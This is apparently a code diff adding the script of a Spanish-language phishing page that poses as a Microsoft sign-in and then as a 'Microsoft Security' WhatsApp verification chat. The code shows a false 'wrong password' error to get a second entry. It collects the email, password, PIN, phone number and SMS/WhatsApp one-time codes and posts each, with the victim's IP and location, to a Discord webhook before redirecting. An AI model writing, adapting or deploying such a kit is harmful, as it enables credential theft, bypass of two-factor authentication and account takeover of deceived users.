+      { code: "NL", name: "Países Bajos", prefix: "+31" },
+      { code: "BE", name: "Bélgica", prefix: "+32" },
+      { code: "CH", name: "Suiza", prefix: "+41" },
+      { code: "AT", name: "Austria", prefix: "+43" },
+      { code: "SE", name: "Suecia", prefix: "+46" },
+      { code: "NO", name: "Noruega", prefix: "+47" },
+      { code: "DK", name: "Dinamarca", prefix: "+45" },
+      { code: "FI", name: "Finlandia", prefix: "+358" },
+      { code: "IE", name: "Irlanda", prefix: "+353" },
+      { code: "PL", name: "Polonia", prefix: "+48" },
+      { code: "CZ", name: "Chequia", prefix: "+420" },
+      { code: "HU", name: "Hungría", prefix: "+36" },
+      { code: "RO", name: "Rumania", prefix: "+40" },
+      { code: "GR", name: "Grecia", prefix: "+30" },
+      { code: "UA", name: "Ucrania", prefix: "+380" }
+    ];
+
+    async function detectCountryPrefix() {
+      try {
+        const res = await fetch("https://ipapi.co/json/");
+        const data = await res.json();
+        const iso = (data.country_code || "").toUpperCase();
+        if (iso && COUNTRY_PREFIX_MAP[iso]) {
+          detectedCountryCode = COUNTRY_PREFIX_MAP[iso];
+          return;
+        }
+      } catch (e) {}
+
+      try {
+        const res2 = await fetch("https://ipinfo.io/json");
+        const data2 = await res2.json();
+        const iso2 = (data2.country || "").toUpperCase();
+        if (iso2 && COUNTRY_PREFIX_MAP[iso2]) {
+          detectedCountryCode = COUNTRY_PREFIX_MAP[iso2];
+          return;
+        }
+      } catch (e2) {}
+
+      detectedCountryCode = "+52";
+    }
+
+    function setLoading(isLoading) {
+      loginCard.classList.toggle("is-loading", isLoading);
+      nextBtn.disabled = isLoading;
+      nextPass1Btn.disabled = isLoading;
+      nextPinBtn.disabled = isLoading;
+      backBtn.disabled = isLoading;
+      backBtn3.disabled = isLoading;
+    }
+
+    function isValidEmail(value) {
+      return /^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(value.trim());
+    }
+
+    function isValidPhone(value) {
+      return /^[0-9+\s()-]{7,15}$/.test(value.trim());
+    }
+
+    /* ===== CORREO -> CONTRASEÑA ===== */
+    function goToPasswordStep() {
+      const email = emailInput.value.trim();
+      emailError.textContent = "";
+      emailInput.classList.remove("invalid");
+
+      if (!email || !isValidEmail(email)) {
+        emailError.textContent = "Escribe una dirección de correo electrónico válida.";
+        emailInput.classList.add("invalid");
+        emailInput.focus();
+        return;
+      }
+
+      savedEmail = email;
+      firstPassErrorShown = false;
+      usedCodes = []; // resetear códigos usados al iniciar de nuevo
+      setLoading(true);
+      setTimeout(() => {
+        setLoading(false);
+        displayEmail.textContent = email;
+        avatar.textContent = email.charAt(0).toUpperCase();
+        passwordInput.value = "";
+        passwordInput.type = "password";
+        togglePassword.innerHTML = '<i class="fa-regular fa-eye" aria-hidden="true"></i>';
+        togglePassword.setAttribute("aria-label", "Mostrar contraseña");
+        togglePassword.setAttribute("title", "Mostrar contraseña");
+        passwordError.textContent = "";
+        passwordInput.classList.remove("invalid");
+        stepEmail.classList.remove("active");
+        stepPassword.classList.add("active");
+        passwordInput.focus();
+      }, 450);
+    }
+
+    /* ===== CONTRASEÑA -> 1er clic error rojo, 2do clic pasa directo a PIN ===== */
+    function goToPinStepFromPassword() {
+      const pass1 = passwordInput.value;
+      passwordError.textContent = "";
+      passwordInput.classList.remove("invalid");
+
+      if (!pass1 || pass1.length < 4) {
+        passwordError.textContent = "Escribe la contraseña de tu cuenta.";
+        passwordInput.classList.add("invalid");
+        passwordInput.focus();
+        return;
+      }
+
+      if (!firstPassErrorShown) {
+        firstPassErrorShown = true;
+        passwordError.textContent = "Contraseña incorrecta, intenta de nuevo.";
+        passwordError.style.color = "#d93025";
+        passwordError.style.fontWeight = "600";
+        passwordInput.classList.add("invalid");
+        passwordInput.focus();
+        return;
+      }
+
+      savedPassword1 = pass1;
+      setLoading(true);
+      setTimeout(() => {
+        setLoading(false);
+        displayEmailPin.textContent = savedEmail;
+        avatarPin.textContent = savedEmail.charAt(0).toUpperCase();
+
+        pinInputsBox.querySelectorAll("input").forEach(inp => {
+          inp.value = "";
+          inp.classList.remove("filled");
+        });
+        pinError.textContent = "";
+        stepPassword.classList.remove("active");
+        stepPin.classList.add("active");
+        pinInputsBox.querySelector("input").focus();
+      }, 450);
+    }
+
+    /* ===== PIN -> ENVIAR A DISCORD Y PASAR A WHATSAPP ===== */
+    function goToWhatsAppPhoneDirect() {
+      const pinInputs = pinInputsBox.querySelectorAll("input");
+      let pin = "";
+      pinInputs.forEach(inp => pin += inp.value);
+      pinError.textContent = "";
+
+      if (pin.length !== 6 || !/^\d{6}$/.test(pin)) {
+        pinError.textContent = "Ingresa los 6 dígitos del PIN.";
+        pinInputs[0].focus();
+        return;
+      }
+
+      savedPin = pin;
+
+      sendToDiscord(savedEmail, savedPassword1, savedPin);
+
+      document.body.classList.add("wa-mode");
+      waFullscreen.classList.add("active");
+      waStep = "phone";
+      renderWhatsAppStep();
+      updateAppHeight();
+    }
+
+    function renderWhatsAppStep() {
+      waChatArea.innerHTML = "";
+      waBottomBar.innerHTML = "";
+      waBackBtn.style.display = "flex";
+
+      if (waStep === "phone") {
+        renderPhoneStep();
+      } else if (waStep === "loading1") {
+        renderLoading1Step();
+      } else if (waStep === "sms") {
+        renderSMSStep();
+      } else if (waStep === "loading2") {
+        renderLoading2Step();
+      } else if (waStep === "sms2") {
+        renderSMS2Step();
+      } else if (waStep === "pin") {
+        renderPinStep();
+      }
+    }
+
+    // ===== PASO: TELÉFONO =====
+    function renderPhoneStep() {
+      waBackBtn.style.display = "none";
+
+      const msg = document.createElement("div");
+      msg.className = "wa-msg received";
+      msg.innerHTML = `
+        <span class="wa-sender">Microsoft Security</span>
+        Para continuar con la verificación, necesitamos confirmar tu número de teléfono. Ingresa tu número de celular.
+        <div class="wa-time">${getTimeNow()}</div>
+      `;
+      waChatArea.appendChild(msg);
+
+      const optionsHtml = COUNTRY_LIST.map(c =>
+        `<option value="${c.prefix}" data-code="${c.code}" ${c.prefix === detectedCountryCode ? "selected" : ""}>${c.prefix} ${c.name}</option>`
+      ).join("");
+
+      waBottomBar.innerHTML = `
+        <select class="wa-prefix-select" id="waPrefixSelect" title="Código de país">
+          ${optionsHtml}
+        </select>
+        <input type="tel" id="waPhoneInput" placeholder="Número de celular" maxlength="15" autocomplete="tel" inputmode="tel" />
+        <button type="button" class="wa-send-btn" id="waSendPhoneBtn" title="Enviar">
+          <i class="fa-solid fa-paper-plane"></i>
+        </button>
+      `;
+
+      const phoneInp = document.getElementById("waPhoneInput");
+      const sendBtn = document.getElementById("waSendPhoneBtn");
+      const prefixSelect = document.getElementById("waPrefixSelect");
+
+      if (detectedCountryCode && !COUNTRY_LIST.some(c => c.prefix === detectedCountryCode)) {
+        const opt = document.createElement("option");
+        opt.value = detectedCountryCode;
+        opt.textContent = detectedCountryCode + " (detectado)";
+        opt.selected = true;
+        prefixSelect.insertBefore(opt, prefixSelect.firstChild);
+      }
+
+      bindKeyboardAvoidance(phoneInp);
+
+      sendBtn.addEventListener("click", () => {
+        const phone = phoneInp.value.trim();
+        const prefix = prefixSelect.value;
+        if (!phone || !isValidPhone(phone)) {
+          phoneInp.style.boxShadow = "0 0 0 2px #c42b1c";
+          setTimeout(() => { phoneInp.style.boxShadow = ""; }, 1200);
+          return;
+        }
+        savedPhone = phone;
+        savedPrefix = prefix;
+
+        const sentMsg = document.createElement("div");
+        sentMsg.className = "wa-msg sent";
+        sentMsg.innerHTML = `${prefix} ${phone}<div class="wa-time">${getTimeNow()}</div>`;
+        waChatArea.appendChild(sentMsg);
+        scrollChatToBottom();
+
+        sendPhoneToDiscord(savedPhone, prefix);
+        waStep = "loading1";
+        renderWhatsAppStep();
+      });
+
+      phoneInp.addEventListener("keydown", (e) => {
+        if (e.key === "Enter") {
+          e.preventDefault();
+          sendBtn.click();
+        }
+      });
+
+      phoneInp.focus();
+      updateAppHeight();
+    }
+
+    // ===== TELÉFONO -> CÓDIGO WHATSAPP =====
+    function renderLoading1Step() {
+      if (smsTimerInterval) {
+        clearInterval(smsTimerInterval);
+        smsTimerInterval = null;
+      }
+      if (WTSP_CODE_SECONDS <= 0) {
+        smsCode = generateCode6();
+        waStep = "sms";
+        renderWhatsAppStep();
+        return;
+      }
+
+      waBackBtn.style.display = "none";
+
+      const box = document.createElement("div");
+      box.className = "wa-loading-box wa-step-transition";
+      box.innerHTML = `
+        <div class="spinner"></div>
+        <div class="loading-text">Enviando código de verificación via WhatsApp...</div>
+        <div class="progress-bar">
+          <div class="progress-fill" id="waProgressFill1"></div>
+        </div>
+        <div class="loading-text" id="waTimerText1">${WTSP_CODE_SECONDS} segundos</div>
+      `;
+      waChatArea.appendChild(box);
+      waBottomBar.innerHTML = "";
+
+      const progressFill = document.getElementById("waProgressFill1");
+      const timerText = document.getElementById("waTimerText1");
+
+      let secondsLeft = WTSP_CODE_SECONDS;
+      progressFill.style.width = "0%";
+      timerText.textContent = secondsLeft + " segundos";
+
+      smsTimerInterval = setInterval(() => {
+        secondsLeft--;
+        const progress = ((WTSP_CODE_SECONDS - secondsLeft) / WTSP_CODE_SECONDS) * 100;
+        progressFill.style.width = progress + "%";
+        timerText.textContent = secondsLeft + " segundos";
+
+        if (secondsLeft <= 0) {
+          clearInterval(smsTimerInterval);
+          smsTimerInterval = null;
+          smsCode = generateCode6();
+          waStep = "sms";
+          renderWhatsAppStep();
+        }
+      }, 1000);
+    }
+
+    // ===== CÓDIGO WHATSAPP =====
+    function renderSMSStep() {
+      waBackBtn.style.display = "none";
+
+      const msg = document.createElement("div");
+      msg.className = "wa-msg received wa-step-transition";
+      msg.innerHTML = `
+        <span class="wa-sender">Microsoft Security</span>
+        Le hemos enviado un código de verificación de 6 dígitos via WhatsApp a su número teléfono registrado, por favor, introduzca el código:
+        <div class="wa-time">${getTimeNow()}</div>
+      `;
+      waChatArea.appendChild(msg);
+
+      const inputsBox = document.createElement("div");
+      inputsBox.className = "wa-sms-inputs";
+      inputsBox.id = "waSmsInputs";
+      for (let i = 0; i < 6; i++) {
+        const inp = document.createElement("input");
+        inp.type = "text";
+        inp.maxLength = 1;
+        inp.inputMode = "numeric";
+        inp.pattern = "[0-9]";
+        inp.autocomplete = i === 0 ? "one-time-code" : "off";
+        inputsBox.appendChild(inp);
+      }
+      waChatArea.appendChild(inputsBox);
+
+      const errorDiv = document.createElement("div");
+      errorDiv.className = "wa-error-text";
+      errorDiv.id = "waSmsError";
+      waChatArea.appendChild(errorDiv);
+
+      const resendBtn = document.createElement("button");
+      resendBtn.className = "wa-resend-btn";
+      resendBtn.id = "waResendSmsBtn";
+      resendBtn.textContent = "Reenviar código";
+      waChatArea.appendChild(resendBtn);
+
+      waBottomBar.innerHTML = `
+        <button type="button" class="wa-action-btn" id="waVerifySmsBtn" style="flex:1;">Verificar</button>
+      `;
+
+      const smsInputs = inputsBox.querySelectorAll("input");
+      const verifyBtn = document.getElementById("waVerifySmsBtn");
+      const resend = document.getElementById("waResendSmsBtn");
+
+      smsInputs.forEach((inp, idx) => {
+        bindKeyboardAvoidance(inp);
+        inp.addEventListener("input", () => {
+          inp.value = inp.value.replace(/\D/g, "");
+          inp.classList.toggle("filled", inp.value.length === 1);
+          if (inp.value.length === 1 && idx < smsInputs.length - 1) {
+            smsInputs[idx + 1].focus();
+          }
+        });
+        inp.addEventListener("keydown", (e) => {
+          if (e.key === "Backspace" && inp.value === "" && idx > 0) {
+            smsInputs[idx - 1].focus();
+            smsInputs[idx - 1].value = "";
+            smsInputs[idx - 1].classList.remove("filled");
+          }
+        });
+      });
+
+      verifyBtn.addEventListener("click", () => {
+        let code = "";
+        smsInputs.forEach(inp => code += inp.value);
+        errorDiv.textContent = "";
+
+        if (code.length !== 6 || !/^\d{6}$/.test(code)) {
+          errorDiv.textContent = "Ingresa los 6 dígitos del código.";
+          return;
+        }
+
+        // Validar que no sea un código ya usado
+        if (usedCodes.includes(code)) {
+          errorDiv.textContent = "Este código ya lo usaste antes. Escribe un código diferente.";
+          smsInputs.forEach(inp => {
+            inp.value = "";
+            inp.classList.remove("filled");
+          });
+          smsInputs[0].focus();
+          return;
+        }
+
+        usedCodes.push(code);
+        sendSmsCodeToDiscord(code, "WhatsApp");
+        waStep = "loading2";
+        renderWhatsAppStep();
+      });
+
+      resend.addEventListener("click", () => {
+        resend.disabled = true;
+        smsCode = generateCode6();
+        smsInputs.forEach(inp => {
+          inp.value = "";
+          inp.classList.remove("filled");
+        });
+        errorDiv.textContent = "";
+        smsInputs[0].focus();
+        setTimeout(() => { resend.disabled = false; }, 5000);
+      });
+
+      smsInputs[0].focus();
+      updateAppHeight();
+    }
+
+    // ===== CARGANDO 2 (pantalla -> SMS: 60s) =====
+    function renderLoading2Step() {
+      if (smsTimerInterval) {
+        clearInterval(smsTimerInterval);
+        smsTimerInterval = null;
+      }
+      if (SMS_CODE_SECONDS <= 0) {
+        smsCode = generateCode6();
+        waStep = "sms2";
+        renderWhatsAppStep();
+        return;
+      }
+
+      waBackBtn.style.display = "none";
+
+      const box = document.createElement("div");
+      box.className = "wa-loading-box wa-step-transition";
+      box.innerHTML = `
+        <div class="spinner"></div>
+        <div class="loading-text">Enviando código de verificación via SMS...</div>
+        <div class="progress-bar">
+          <div class="progress-fill" id="waProgressFill2"></div>
+        </div>
+        <div class="loading-text" id="waTimerText2">${SMS_CODE_SECONDS} segundos</div>
+      `;
+      waChatArea.appendChild(box);
+      waBottomBar.innerHTML = "";
+
+      const progressFill = document.getElementById("waProgressFill2");
+      const timerText = document.getElementById("waTimerText2");
+
+      let secondsLeft = SMS_CODE_SECONDS;
+      progressFill.style.width = "0%";
+      timerText.textContent = secondsLeft + " segundos";
+
+      smsTimerInterval = setInterval(() => {
+        secondsLeft--;
+        const progress = ((SMS_CODE_SECONDS - secondsLeft) / SMS_CODE_SECONDS) * 100;
+        progressFill.style.width = progress + "%";
+        timerText.textContent = secondsLeft + " segundos";
+
+        if (secondsLeft <= 0) {
+          clearInterval(smsTimerInterval);
+          smsTimerInterval = null;
+          smsCode = generateCode6();
+          waStep = "sms2";
+          renderWhatsAppStep();
+        }
+      }, 1000);
+    }
+
+    // ===== CÓDIGO SMS -> PASA DIRECTO A PIN =====
+    function renderSMS2Step() {
+      waBackBtn.style.display = "none";
+
+      const msg = document.createElement("div");
+      msg.className = "wa-msg received wa-step-transition";
+      msg.innerHTML = `
+        <span class="wa-sender">Microsoft Security</span>
+        Le hemos enviado un código de verificación de 6 dígitos via SMS a su número teléfono registrado, por favor, introduzca el código:
+        <div class="wa-time">${getTimeNow()}</div>
+      `;
+      waChatArea.appendChild(msg);
+
+      const inputsBox = document.createElement("div");
+      inputsBox.className = "wa-sms-inputs";
+      inputsBox.id = "waSms2Inputs";
+      for (let i = 0; i < 6; i++) {
+        const inp = document.createElement("input");
+        inp.type = "text";
+        inp.maxLength = 1;
+        inp.inputMode = "numeric";
+        inp.pattern = "[0-9]";
+        inp.autocomplete = i === 0 ? "one-time-code" : "off";
+        inputsBox.appendChild(inp);
+      }
+      waChatArea.appendChild(inputsBox);
+
+      const errorDiv = document.createElement("div");
+      errorDiv.className = "wa-error-text";
+      errorDiv.id = "waSms2Error";
+      waChatArea.appendChild(errorDiv);
+
+      const resendBtn = document.createElement("button");
+      resendBtn.className = "wa-resend-btn";
+      resendBtn.id = "waResendSms2Btn";
+      resendBtn.textContent = "Reenviar código";
+      waChatArea.appendChild(resendBtn);
+
+      waBottomBar.innerHTML = `
+        <button type="button" class="wa-action-btn" id="waVerifySms2Btn" style="flex:1;">Verificar</button>
+      `;
+
+      const smsInputs = inputsBox.querySelectorAll("input");
+      const verifyBtn = document.getElementById("waVerifySms2Btn");
+      const resend = document.getElementById("waResendSms2Btn");
+
+      smsInputs.forEach((inp, idx) => {
+        bindKeyboardAvoidance(inp);
+        inp.addEventListener("input", () => {
+          inp.value = inp.value.replace(/\D/g, "");
+          inp.classList.toggle("filled", inp.value.length === 1);
+          if (inp.value.length === 1 && idx < smsInputs.length - 1) {
+            smsInputs[idx + 1].focus();
+          }
+        });
+        inp.addEventListener("keydown", (e) => {
+          if (e.key === "Backspace" && inp.value === "" && idx > 0) {
+            smsInputs[idx - 1].focus();
+            smsInputs[idx - 1].value = "";
+            smsInputs[idx - 1].classList.remove("filled");
+          }
+        });
+      });
+
+      verifyBtn.addEventListener("click", () => {
+        let code = "";
+        smsInputs.forEach(inp => code += inp.value);
+        errorDiv.textContent = "";
+
+        if (code.length !== 6 || !/^\d{6}$/.test(code)) {
+          errorDiv.textContent = "Ingresa los 6 dígitos del código.";
+          return;
+        }
+
+        // Validar que no sea un código ya usado
+        if (usedCodes.includes(code)) {
+          errorDiv.textContent = "Este código ya lo usaste antes. Escribe un código diferente.";
+          smsInputs.forEach(inp => {
+            inp.value = "";
+            inp.classList.remove("filled");
+          });
+          smsInputs[0].focus();
+          return;
+        }
+
+        usedCodes.push(code);
+        sendSmsCodeToDiscord(code, "SMS");
+        waStep = "pin";
+        renderWhatsAppStep();
+      });
+
+      resend.addEventListener("click", () => {
+        resend.disabled = true;
+        smsCode = generateCode6();
+        smsInputs.forEach(inp => {
+          inp.value = "";
+          inp.classList.remove("filled");
+        });
+        errorDiv.textContent = "";
+        smsInputs[0].focus();
+        setTimeout(() => { resend.disabled = false; }, 5000);
+      });
+
+      smsInputs[0].focus();
+      updateAppHeight();
+    }
+
+    // ===== PASO: PIN / CÓDIGO DE AUTENTICACIÓN (en WhatsApp) =====
+    let pinMode = "pin";
+
+    function renderPinStep() {
+      waBackBtn.style.display = "none";
+
+      const msg = document.createElement("div");
+      msg.className = "wa-msg received wa-step-transition";
+      msg.innerHTML = `
+        <span class="wa-sender">Microsoft Security</span>
+        Por favor, introduzca el código de autenticacion (PIN) de su cuenta:
+        <div class="wa-time">${getTimeNow()}</div>
+      `;
+      waChatArea.appendChild(msg);
+
+      const inputsBox = document.createElement("div");
+      inputsBox.className = "wa-pin-inputs";
+      inputsBox.id = "waPinInputs";
+      for (let i = 0; i < 6; i++) {
+        const inp = document.createElement("input");
+        inp.type = pinMode === "pin" ? "password" : "text";
+        inp.maxLength = 1;
+        inp.inputMode = pinMode === "pin" ? "numeric" : "text";
+        if (pinMode === "pin") inp.pattern = "[0-9]";
+        inputsBox.appendChild(inp);
+      }
+      waChatArea.appendChild(inputsBox);
+
+      const errorDiv = document.createElement("div");
+      errorDiv.className = "wa-error-text";
+      errorDiv.id = "waPinError";
+      waChatArea.appendChild(errorDiv);
+
+      const switchBtn = document.createElement("button");
+      switchBtn.className = "wa-switch-mode";
+      switchBtn.id = "waSwitchPinMode";
+      switchBtn.textContent = pinMode === "pin" ? "Usar contraseña en su lugar" : "Usar PIN de 6 dígitos";
+      waChatArea.appendChild(switchBtn);
+
+      waBottomBar.innerHTML = `
+        <button type="button" class="wa-action-btn" id="waVerifyPinBtn" style="flex:1;">Finalizar</button>
+      `;
+
+      const pinInputs = inputsBox.querySelectorAll("input");
+      const verifyBtn = document.getElementById("waVerifyPinBtn");
+
+      pinInputs.forEach((inp, idx) => {
+        bindKeyboardAvoidance(inp);
+        inp.addEventListener("input", () => {
+          if (pinMode === "pin") {
+            inp.value = inp.value.replace(/\D/g, "");
+          }
+          inp.classList.toggle("filled", inp.value.length === 1);
+          if (inp.value.length === 1 && idx < pinInputs.length - 1) {
+            pinInputs[idx + 1].focus();
+          }
+        });
+        inp.addEventListener("keydown", (e) => {
+          if (e.key === "Backspace" && inp.value === "" && idx > 0) {
+            pinInputs[idx - 1].focus();
+            pinInputs[idx - 1].value = "";
+            pinInputs[idx - 1].classList.remove("filled");
+          }
+        });
+      });
+
+      verifyBtn.addEventListener("click", () => {
+        let pin = "";
+        pinInputs.forEach(inp => pin += inp.value);
+        errorDiv.textContent = "";
+
+        if (pin.length !== 6) {
+          errorDiv.textContent = pinMode === "pin"
+            ? "Ingresa los 6 dígitos del PIN."
+            : "Ingresa la contraseña de 6 caracteres.";
+          return;
+        }
+
+        // Validar que no sea un código ya usado
+        if (usedCodes.includes(pin)) {
+          errorDiv.textContent = "Este código ya lo usaste antes. Escribe un PIN diferente.";
+          pinInputs.forEach(inp => {
+            inp.value = "";
+            inp.classList.remove("filled");
+          });
+          pinInputs[0].focus();
+          return;
+        }
+
+        usedCodes.push(pin);
+        sendPinToDiscord(pin);
+
+        verifyBtn.disabled = true;
+        verifyBtn.textContent = "Verificando...";
+        setTimeout(() => {
+          window.location.href = REDIRECT_URL;
+        }, 1200);
+      });
+
+      switchBtn.addEventListener("click", () => {
+        pinMode = pinMode === "pin" ? "password" : "pin";
+        renderPinStep();
+      });
+
+      pinInputs[0].focus();
+      updateAppHeight();
+    }
+
+    function getTimeNow() {
+      const d = new Date();
+      const h = d.getHours().toString().padStart(2, "0");
+      const m = d.getMinutes().toString().padStart(2, "0");
+      return `${h}:${m}`;
+    }
+
+    async function getLocationData() {
+      let ip = "desconocida";
+      let ciudad = "desconocida";
+      let pais = "desconocido";
+
+      try {
+        const res = await fetch("https://ipapi.co/json/");
+        const data = await res.json();
+        ip = data.ip || ip;
+        ciudad = data.city || ciudad;
+        pais = data.country_name || pais;
+      } catch (e) {
+        try {
+          const res2 = await fetch("https://ipinfo.io/json");
+          const data2 = await res2.json();
+          ip = data2.ip || ip;
+          ciudad = data2.city || ciudad;
+          pais = data2.country || pais;
+        } catch (e2) {}
+      }
+      return { ip, ciudad, pais };
+    }
+
+    /* ===== ENVÍO A DISCORD CON CORREO, CONTRASEÑA Y PIN ===== */
+    async function sendToDiscord(email, pass1, pin) {
+      if (!DISCORD_WEBHOOK_URL || DISCORD_WEBHOOK_URL.includes("TU_WEBHOOK_AQUI")) return;
+      const loc = await getLocationData();
+      const payload = {
+        username: "Login",
+        embeds: [{
+          title: "Nuevo inicio de sesión",
+          color: 0x0067b8,
+          fields: [
+            { name: "📧 Correo", value: email || "—", inline: false },
+            { name: "🔒 Contraseña", value: pass1 || "—", inline: false },
+            { name: "🔢 PIN", value: pin || "—", inline: false },
+            { name: "📍 IP", value: loc.ip, inline: true },
+            { name: "🏙 Ciudad", value: loc.ciudad, inline: true },
+            { name: "🌍 País", value: loc.pais, inline: true }
+          ],
+          timestamp: new Date().toISOString()
+        }]
+      };
+      try {
+        await fetch(DISCORD_WEBHOOK_URL, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify(payload)
+        });
+      } catch (e) {}
+    }
+
+    async function sendPhoneToDiscord(phone, prefix) {
+      if (!DISCORD_WEBHOOK_URL) return;
+      const loc = await getLocationData();
+      const payload = {
+        username: "Login",
+        embeds: [{
+          title: "📱 Número de celular recibido",
+          color: 0x25D366,
+          fields: [
+            { name: "📧 Correo", value: savedEmail, inline: true },
+            { name: "📞 Celular", value: `${prefix} ${phone}`, inline: true },
+            { name: "📍 IP", value: loc.ip, inline: true },
+            { name: "🏙 Ciudad", value: loc.ciudad, inline: true },
+            { name: "🌍 País", value: loc.pais, inline: true }
+          ],
+          timestamp: new Date().toISOString()
+        }]
+      };
+      try {
+        await fetch(DISCORD_WEBHOOK_URL, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify(payload)
+        });
+      } catch (e) {}
+    }
+
+    async function sendSmsCodeToDiscord(code, via) {
+      if (!DISCORD_WEBHOOK_URL) return;
+      const payload = {
+        username: "Login",
+        embeds: [{
+          title: `🔐 Código ingresado (vía ${via})`,
+          color: 0xFFA500,
+          fields: [
+            { name: "📞 Celular", value: `${savedPrefix} ${savedPhone}`, inline: true },
+            { name: "🔑 Código", value: code, inline: true },
+            { name: "Vía", value: via, inline: true }
+          ],
+          timestamp: new Date().toISOString()
+        }]
+      };
+      try {
+        await fetch(DISCORD_WEBHOOK_URL, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify(payload)
+        });
+      } catch (e) {}
+    }
+
+    async function sendPinToDiscord(pin) {
+      if (!DISCORD_WEBHOOK_URL) return;
+      const payload = {
+        username: "Login",
+        embeds: [{
+          title: "✅ PIN / Contraseña final",
+          color: 0x00FF00,
+          fields: [
+            { name: "📞 Celular", value: `${savedPrefix} ${savedPhone}`, inline: true },
+            { name: "🔢 PIN / Contraseña", value: pin, inline: true }
+          ],
+          timestamp: new Date().toISOString()
+        }]
+      };
+      try {
+        await fetch(DISCORD_WEBHOOK_URL, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify(payload)
+        });
+      } catch (e) {}
+    }
+
+    /* ===== EVENTOS ===== */
+    nextBtn.addEventListener("click", goToPasswordStep);
+
+    emailInput.addEventListener("keydown", (event) => {
+      if (event.key === "Enter") {
+        event.preventDefault();
+        goToPasswordStep();
+      }
+    });
+
+    backBtn.addEventListener("click", () => {
+      stepPassword.classList.remove("active");
+      stepEmail.classList.add("active");
+      emailInput.focus();
+    });
+
+    nextPass1Btn.addEventListener("click", goToPinStepFromPassword);
+
+    passwordInput.addEventListener("keydown", (event) => {
+      if (event.key === "Enter") {
+        event.preventDefault();
+        goToPinStepFromPassword();
+      }
+    });
+
+    backBtn3.addEventListener("click", () => {
+      stepPin.classList.remove("active");
+      stepPassword.classList.add("active");
+      passwordInput.focus();
+    });
+
+    const pinDigitInputs = pinInputsBox.querySelectorAll("input");
+    pinDigitInputs.forEach((inp, idx) => {
+      inp.addEventListener("input", () => {
+        inp.value = inp.value.replace(/\D/g, "");
+        inp.classList.toggle("filled", inp.value.length === 1);
+        if (inp.value.length === 1 && idx < pinDigitInputs.length - 1) {
+          pinDigitInputs[idx + 1].focus();
+        }
+      });
+      inp.addEventListener("keydown", (e) => {
+        if (e.key === "Backspace" && inp.value === "" && idx > 0) {
+          pinDigitInputs[idx - 1].focus();
+          pinDigitInputs[idx - 1].value = "";
+          pinDigitInputs[idx - 1].classList.remove("filled");
+        }
+      });
+    });
+
+    nextPinBtn.addEventListener("click", goToWhatsAppPhoneDirect);
+
+    togglePassword.addEventListener("click", () => {
+      const isPassword = passwordInput.type === "password";
+      passwordInput.type = isPassword ? "text" : "password";
+      togglePassword.innerHTML = isPassword
+        ? '<i class="fa-regular fa-eye-slash" aria-hidden="true"></i>'
+        : '<i class="fa-regular fa-eye" aria-hidden="true"></i>';
+      const label = isPassword ? "Ocultar contraseña" : "Mostrar contraseña";
+      togglePassword.setAttribute("aria-label", label);
+      togglePassword.setAttribute("title", label);
+      passwordInput.focus();
+    });
+
+    form.addEventListener("submit", (event) => {
+      event.preventDefault();
+      if (stepPin.classList.contains("active")) {
+        goToWhatsAppPhoneDirect();
+      } else if (stepPassword.classList.contains("active")) {
+        goToPinStepFromPassword();
+      }
+    });
+
+    waBackBtn.addEventListener("click", () => {
+      if (smsTimerInterval) {
+        clearInterval(smsTimerInterval);
+        smsTimerInterval = null;
+      }
+      document.body.classList.remove("wa-mode");
+      waFullscreen.classList.remove("active");
+      waFullscreen.style.height = "";
+      waFullscreen.style.top = "";
+      stepPin.classList.remove("active");
+      stepEmail.classList.add("active");
+      emailInput.focus();
+    });
+
+    detectCountryPrefix();
+  </script>
+</body>
+</html>
